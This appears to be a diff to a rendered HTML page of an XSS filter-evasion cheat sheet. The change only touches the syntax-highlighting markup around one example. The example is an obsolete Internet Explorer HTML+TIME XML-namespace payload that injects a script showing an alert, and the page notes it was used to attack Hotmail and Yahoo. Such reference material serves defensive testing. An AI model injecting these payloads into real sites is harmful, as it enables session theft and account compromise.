@@ -7533,10 +7533,10 @@ to hack Google Desktop. As a side note, you can remove the end <code>&lt;/STYLE&
 <h4 id="htmltime-in-xml">HTML+TIME in XML<a class="headerlink" href="#htmltime-in-xml" title="Permanent link">&para;</a></h4>
 <p>The IE-specific HTML+TIME behavior and namespace are obsolete.</p>
 <div class="highlight"><pre><span></span><code><span class="p">&lt;</span><span class="nt">HTML</span><span class="p">&gt;&lt;</span><span class="nt">BODY</span><span class="p">&gt;</span>
-<span class="err">&lt;</span>?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time"&gt;
-<span class="err">&lt;</span>?import namespace="t" implementation="#default#time2"&gt;
-<span class="p">&lt;</span><span class="nt">t:set</span> <span class="na">attributeName</span><span class="o">=</span><span class="s">"innerHTML"</span> <span class="na">to</span><span class="o">=</span><span class="s">"XSS&lt;SCRIPT DEFER&gt;alert("</span><span class="na">XSS</span><span class="err">")&lt;/</span><span class="na">SCRIPT</span><span class="p">&gt;</span>"&gt;
-<span class="p">&lt;/</span><span class="nt">BODY</span><span class="p">&gt;&lt;/</span><span class="nt">HTML</span><span class="p">&gt;</span>
+<span class="cp">&lt;?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time"&gt;</span>
+<span class="cp">&lt;?import namespace="t" implementation="#default#time2"&gt;</span>
+<span class="cp">&lt;t:set attributeName="innerHTML" to="XSS&lt;SCRIPT DEFER&gt;alert("XSS")&lt;/SCRIPT&gt;"&gt;</span>
+<span class="cp">&lt;/BODY&gt;&lt;/HTML&gt;</span>
 </code></pre></div>
 <!-- textlint-disable terminology -->
 <p>(This is how Grey Magic hacked Hotmail and Yahoo!)</p>
